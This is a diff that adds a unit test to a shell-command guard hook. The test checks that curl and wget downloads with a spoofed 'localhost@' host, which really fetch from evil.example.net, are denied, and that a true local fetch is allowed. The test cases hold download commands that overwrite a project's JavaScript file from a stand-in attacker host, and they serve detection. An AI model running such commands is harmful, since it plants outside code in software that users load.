@@ -153,6 +153,17 @@ class PackageManagerGuardTest(HookTestCase):
             with self.subTest(command=command):
                 self.assertIsNone(self.bash(command))
 
+    def test_local_address_with_userinfo_is_not_local(self):
+        # Хост тут evil.example.net: всё до «@» — имя и пароль, а не адрес своей машины.
+        for command in (
+            "curl -o public/js/app.js http://localhost:5173@cdn.example.com/app.js",
+            "curl -o public/js/app.js http://localhost:x@evil.example.net/app.js",
+            "wget -O public/js/app.js http://127.0.0.1:80@evil.example.net/app.js",
+        ):
+            with self.subTest(command=command):
+                self.assertDenied(self.bash(command))
+        self.assertIsNone(self.bash("curl -o public/js/app.js http://[::1]:5173/app.js"))
+
     def test_reading_node_modules_passes(self):
         for command in (
             "grep -rn 'initializeApp' node_modules/firebase/app/dist | head",
